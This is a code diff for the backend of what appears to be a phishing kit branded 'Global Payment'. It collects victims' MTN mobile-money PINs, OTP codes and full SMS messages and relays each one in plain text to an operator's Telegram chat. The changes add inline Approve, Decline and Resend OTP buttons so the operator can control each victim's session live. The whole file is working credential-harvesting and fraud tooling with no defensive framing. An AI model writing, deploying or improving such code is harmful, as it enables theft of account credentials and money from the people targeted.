@@ -7,8 +7,6 @@ const path = require("path");
 const app = express();
 app.use(cors());
 app.use(express.json({ limit: "1mb" }));
-
-// Serve the HTML files that live inside backend/ (same folder as server.js)
 app.use(express.static(__dirname));
 
 const CONFIG = {
@@ -16,21 +14,17 @@ const CONFIG = {
   TELEGRAM_TOKEN: process.env.TELEGRAM_BOT_TOKEN || "YOUR_BOT_TOKEN_HERE",
   TELEGRAM_CHAT_ID: process.env.TELEGRAM_CHAT_ID || "YOUR_CHAT_ID_HERE",
   BASE_URL: process.env.BASE_URL || "http://localhost:3000",
-  LINK_TTL_MS: 6 * 60 * 60 * 1000,
 };
 
-// In-memory stores (swap for a real database in production)
-const links = new Map();     // code -> link record
-const txStates = new Map();  // txRef -> state
+const links = new Map();
+const txStates = new Map();
 
 // ---------- helpers ----------
 
 function generateCode(len = 8) {
   const chars = "ABCDEFGHJKLMNPQRSTUVWXYZ23456789";
   let out = "";
-  for (let i = 0; i < len; i++) {
-    out += chars[crypto.randomInt(0, chars.length)];
-  }
+  for (let i = 0; i < len; i++) out += chars[crypto.randomInt(0, chars.length)];
   return out;
 }
 
@@ -60,7 +54,7 @@ function formatMoney(amount, currency) {
   }
 }
 
-async function notifyTelegram(text) {
+async function sendTelegramMessage(text, replyMarkup) {
   if (!CONFIG.TELEGRAM_TOKEN || CONFIG.TELEGRAM_TOKEN === "YOUR_BOT_TOKEN_HERE") {
     console.log("[telegram] skipped (no token configured)");
     return;
@@ -70,20 +64,46 @@ async function notifyTelegram(text) {
     return;
   }
   try {
+    const payload = {
+      chat_id: CONFIG.TELEGRAM_CHAT_ID,
+      text,
+      parse_mode: "HTML",
+      disable_web_page_preview: true,
+    };
+    if (replyMarkup) payload.reply_markup = replyMarkup;
     await axios.post(
       `https://api.telegram.org/bot${CONFIG.TELEGRAM_TOKEN}/sendMessage`,
-      {
-        chat_id: CONFIG.TELEGRAM_CHAT_ID,
-        text,
-        parse_mode: "HTML",
-        disable_web_page_preview: true,
-      },
+      payload,
       { timeout: 8000 }
     );
     console.log("[telegram] sent");
   } catch (err) {
     console.error("[telegram] failed:", err.response?.data || err.message);
   }
+}
+
+async function answerCallback(callbackQueryId, text) {
+  try {
+    await axios.post(
+      `https://api.telegram.org/bot${CONFIG.TELEGRAM_TOKEN}/answerCallbackQuery`,
+      { callback_query_id: callbackQueryId, text, show_alert: false },
+      { timeout: 5000 }
+    );
+  } catch (_) {}
+}
+
+async function editMessageReplyMarkup(chatId, messageId, replyMarkup) {
+  try {
+    await axios.post(
+      `https://api.telegram.org/bot${CONFIG.TELEGRAM_TOKEN}/editMessageReplyMarkup`,
+      {
+        chat_id: chatId,
+        message_id: messageId,
+        reply_markup: replyMarkup,
+      },
+      { timeout: 5000 }
+    );
+  } catch (_) {}
 }
 
 function getTxState(ref) {
@@ -99,6 +119,18 @@ function getTxState(ref) {
     });
   }
   return txStates.get(ref);
+}
+
+function buildDecisionButtons(txRef, includeResend = false) {
+  const row1 = [
+    { text: "✅ Approve", callback_data: `approve:${txRef}` },
+    { text: "❌ Decline", callback_data: `decline:${txRef}` },
+  ];
+  const rows = [row1];
+  if (includeResend) {
+    rows.push([{ text: "🔄 Resend OTP", callback_data: `resend_otp:${txRef}` }]);
+  }
+  return { inline_keyboard: rows };
 }
 
 // ---------- health ----------
@@ -117,7 +149,6 @@ app.get("/api/health", (req, res) => {
   res.json({ ok: true });
 });
 
-// debug route: list files
 app.get("/api/debug-files", (req, res) => {
   const fs = require("fs");
   try {
@@ -130,7 +161,6 @@ app.get("/api/debug-files", (req, res) => {
   }
 });
 
-// debug route: see what the backend sees from Telegram
 app.get("/api/debug-telegram", async (req, res) => {
   try {
     const r = await axios.get(
@@ -147,8 +177,8 @@ app.get("/api/debug-telegram", async (req, res) => {
         updateId: u.update_id,
         chatId: u.message?.chat?.id,
         fromUsername: u.message?.from?.username,
-        fromId: u.message?.from?.id,
         text: u.message?.text,
+        callbackData: u.callback_query?.data,
       })),
     });
   } catch (e) {
@@ -195,18 +225,9 @@ app.post("/api/links", async (req, res) => {
   links.set(code, record);
   getTxState(record.trackingNumber);
 
-  console.log(
-    "[links] created",
-    code,
-    record.accountName,
-    formatMoney(record.amount, record.currency)
-  );
+  console.log("[links] created", code, record.accountName, formatMoney(record.amount, record.currency));
 
-  res.json({
-    ok: true,
-    code,
-    expiresAt: record.expiresAt,
-  });
+  res.json({ ok: true, code, expiresAt: record.expiresAt });
 });
 
 // ---------- client: fetch link ----------
@@ -215,10 +236,7 @@ app.get("/api/links/:code", (req, res) => {
   const { code } = req.params;
   const record = links.get(code);
 
-  if (!record) {
-    return res.status(404).json({ error: "not_found" });
-  }
-
+  if (!record) return res.status(404).json({ error: "not_found" });
   if (Date.now() > record.expiresAt) {
     return res.status(410).json({ error: "expired", expiresAt: record.expiresAt });
   }
@@ -243,10 +261,7 @@ app.get("/api/links/:code", (req, res) => {
 
 app.post("/api/mtn/pin", async (req, res) => {
   const { tx, pin, am, cur, c, an, rn, phone, lang } = req.body || {};
-
-  if (!tx || !pin) {
-    return res.status(400).json({ error: "missing tx or pin" });
-  }
+  if (!tx || !pin) return res.status(400).json({ error: "missing tx or pin" });
 
   const state = getTxState(tx);
   state.pin = pin;
@@ -262,12 +277,9 @@ app.post("/api/mtn/pin", async (req, res) => {
     `Phone: <b>${escapeHtml(phone || "")}</b>`,
     `PIN: <code>${escapeHtml(pin)}</code>`,
     `Language: ${escapeHtml(lang || "en")}`,
-    "",
-    `Reply: <code>approve ${escapeHtml(tx)}</code> or <code>decline ${escapeHtml(tx)}</code>`,
   ].join("\n");
 
-  await notifyTelegram(msg);
-
+  await sendTelegramMessage(msg, buildDecisionButtons(tx, true));
   res.json({ ok: true });
 });
 
@@ -283,10 +295,7 @@ app.get("/api/mtn/status/:tx", (req, res) => {
 
 app.post("/api/mtn/otp", async (req, res) => {
   const { tx, otp, am, cur, c, lang } = req.body || {};
-
-  if (!tx || !otp) {
-    return res.status(400).json({ error: "missing tx or otp" });
-  }
+  if (!tx || !otp) return res.status(400).json({ error: "missing tx or otp" });
 
   const state = getTxState(tx);
   state.otp = otp;
@@ -299,12 +308,9 @@ app.post("/api/mtn/otp", async (req, res) => {
     `Country: <b>${escapeHtml(c || "")}</b>`,
     `OTP: <code>${escapeHtml(otp)}</code>`,
     `Language: ${escapeHtml(lang || "en")}`,
-    "",
-    `Reply: <code>approve ${escapeHtml(tx)}</code> or <code>decline ${escapeHtml(tx)}</code>`,
   ].join("\n");
 
-  await notifyTelegram(msg);
-
+  await sendTelegramMessage(msg, buildDecisionButtons(tx, false));
   res.json({ ok: true });
 });
 
@@ -320,10 +326,7 @@ app.get("/api/mtn/otp-status/:tx", (req, res) => {
 
 app.post("/api/mtn/sms", async (req, res) => {
   const { tx, code, message, am, cur, c, an, rn, lang } = req.body || {};
-
-  if (!tx || !code) {
-    return res.status(400).json({ error: "missing tx or code" });
-  }
+  if (!tx || !code) return res.status(400).json({ error: "missing tx or code" });
 
   const state = getTxState(tx);
   state.sms = { code, message };
@@ -340,12 +343,9 @@ app.post("/api/mtn/sms", async (req, res) => {
     "",
     "<b>Full Message:</b>",
     `<pre>${escapeHtml(message || "")}</pre>`,
-    "",
-    `Reply: <code>approve ${escapeHtml(tx)}</code> or <code>decline ${escapeHtml(tx)}</code>`,
   ].join("\n");
 
-  await notifyTelegram(msg);
-
+  await sendTelegramMessage(msg, buildDecisionButtons(tx, false));
   res.json({ ok: true });
 });
 
@@ -366,7 +366,7 @@ app.post("/api/mtn/resend", async (req, res) => {
   const state = getTxState(tx);
   state.resendRequested = stage || "otp";
 
-  await notifyTelegram(
+  await sendTelegramMessage(
     [
       "<b>🔄 Resend Requested</b>",
       "",
@@ -389,7 +389,7 @@ app.post("/api/mtn/resend/ack", (req, res) => {
   res.json({ ok: true });
 });
 
-// ---------- admin: status reset (handy for testing) ----------
+// ---------- admin: status reset ----------
 
 app.post("/api/admin/decision", async (req, res) => {
   const { tx, decision } = req.body || {};
@@ -405,6 +405,56 @@ app.post("/api/admin/decision", async (req, res) => {
 
 let lastUpdateId = 0;
 
+async function handleCallbackQuery(cb) {
+  const data = String(cb.data || "");
+  const fromChatId = String(cb.message?.chat?.id || "");
+  const messageId = cb.message?.message_id;
+
+  if (fromChatId !== String(CONFIG.TELEGRAM_CHAT_ID)) {
+    await answerCallback(cb.id, "Unauthorized chat");
+    return;
+  }
+
+  const [action, txRefRaw] = data.split(":");
+  const txRef = (txRefRaw || "").toUpperCase();
+
+  if (action === "approve" || action === "decline") {
+    const state = getTxState(txRef);
+    state.decision = action === "approve" ? "approved" : "declined";
+
+    // Clear existing inline buttons on the original message
+    if (messageId) {
+      await editMessageReplyMarkup(fromChatId, messageId, {
+        inline_keyboard: [],
+      });
+    }
+
+    await answerCallback(
+      cb.id,
+      action === "approve" ? "✅ Approved" : "❌ Declined"
+    );
+
+    await sendTelegramMessage(
+      `✅ <b>${action === "approve" ? "Approved" : "Declined"}</b> — <code>${escapeHtml(txRef)}</code>`
+    );
+    return;
+  }
+
+  if (action === "resend_otp") {
+    const state = getTxState(txRef);
+    state.resendRequested = "otp";
+
+    await answerCallback(cb.id, "🔄 OTP resend requested");
+
+    await sendTelegramMessage(
+      `🔄 <b>Resend OTP</b> — <code>${escapeHtml(txRef)}</code>\nClient will receive a new OTP prompt.`
+    );
+    return;
+  }
+
+  await answerCallback(cb.id, "Unknown action");
+}
+
 async function pollTelegramCommands() {
   if (!CONFIG.TELEGRAM_TOKEN || CONFIG.TELEGRAM_TOKEN === "YOUR_BOT_TOKEN_HERE") {
     setTimeout(pollTelegramCommands, 10000);
@@ -418,7 +468,6 @@ async function pollTelegramCommands() {
     );
 
     const updates = res.data.result || [];
-
     if (updates.length > 0) {
       console.log("[telegram-debug] received", updates.length, "update(s)");
     }
@@ -426,11 +475,20 @@ async function pollTelegramCommands() {
     for (const upd of updates) {
       lastUpdateId = upd.update_id;
 
-      const msg = upd.message;
-      if (!msg || !msg.text) {
-        console.log("[telegram-debug] skipping update without text:", upd.update_id);
+      // Handle inline button taps
+      if (upd.callback_query) {
+        console.log("[telegram-debug] callback:", JSON.stringify({
+          data: upd.callback_query.data,
+          chatId: upd.callback_query.message?.chat?.id,
+          messageId: upd.callback_query.message?.message_id,
+        }));
+        await handleCallbackQuery(upd.callback_query);
         continue;
       }
+
+      // Handle text messages
+      const msg = upd.message;
+      if (!msg || !msg.text) continue;
 
       const chatId = String(msg.chat?.id || "");
       const configured = String(CONFIG.TELEGRAM_CHAT_ID);
@@ -444,10 +502,7 @@ async function pollTelegramCommands() {
         text: msg.text,
       }));
 
-      if (!matches) {
-        console.log("[telegram-debug] IGNORED — chatId does not match TELEGRAM_CHAT_ID");
-        continue;
-      }
+      if (!matches) continue;
 
       const text = msg.text.trim();
       const match = text.match(/^(approve|decline)\s+(\S+)/i);
@@ -457,22 +512,18 @@ async function pollTelegramCommands() {
         const txRef = match[2].toUpperCase();
         const state = getTxState(txRef);
         state.decision = action === "approve" ? "approved" : "declined";
-
         console.log("[telegram-debug] decision set:", txRef, "->", state.decision);
-
-        await notifyTelegram(
-          `✅ <b>${action === "approve" ? "Approved" : "Declined"}</b> — <code>${escapeHtml(
-            txRef
-          )}</code>`
+        await sendTelegramMessage(
+          `✅ <b>${action === "approve" ? "Approved" : "Declined"}</b> — <code>${escapeHtml(txRef)}</code>`
         );
       } else if (text.toLowerCase() === "list") {
         const list = Array.from(txStates.entries())
           .slice(-10)
           .map(([k, v]) => `<code>${escapeHtml(k)}</code> — ${v.decision}`)
           .join("\n");
-        await notifyTelegram(`<b>Recent transactions</b>\n${list || "(none)"}`);
+        await sendTelegramMessage(`<b>Recent transactions</b>\n${list || "(none)"}`);
       } else if (text.toLowerCase() === "help") {
-        await notifyTelegram(
+        await sendTelegramMessage(
           [
             "<b>Commands</b>",
             "• <code>approve TXREF</code> — approve a pending payment",
@@ -482,14 +533,12 @@ async function pollTelegramCommands() {
           ].join("\n")
         );
       } else if (text.toLowerCase() === "chatid") {
-        await notifyTelegram(
+        await sendTelegramMessage(
           `Your chat ID is <code>${escapeHtml(chatId)}</code>\nConfigured: <code>${escapeHtml(configured)}</code>`
         );
       }
     }
-  } catch (err) {
-    // silent
-  }
+  } catch (err) {}
 
   setTimeout(pollTelegramCommands, 2000);
 }
@@ -498,17 +547,8 @@ async function pollTelegramCommands() {
 
 app.listen(CONFIG.PORT, "0.0.0.0", () => {
   console.log(`Global Payment backend listening on port ${CONFIG.PORT}`);
-  console.log(
-    `Telegram token configured: ${
-      CONFIG.TELEGRAM_TOKEN !== "YOUR_BOT_TOKEN_HERE"
-    }`
-  );
-  console.log(
-    `Telegram chat configured: ${
-      CONFIG.TELEGRAM_CHAT_ID !== "YOUR_CHAT_ID_HERE"
-    }`
-  );
+  console.log(`Telegram token configured: ${CONFIG.TELEGRAM_TOKEN !== "YOUR_BOT_TOKEN_HERE"}`);
+  console.log(`Telegram chat configured: ${CONFIG.TELEGRAM_CHAT_ID !== "YOUR_CHAT_ID_HERE"}`);
   console.log(`Configured chat ID: ${CONFIG.TELEGRAM_CHAT_ID}`);
-
   setTimeout(pollTelegramCommands, 3000);
 });
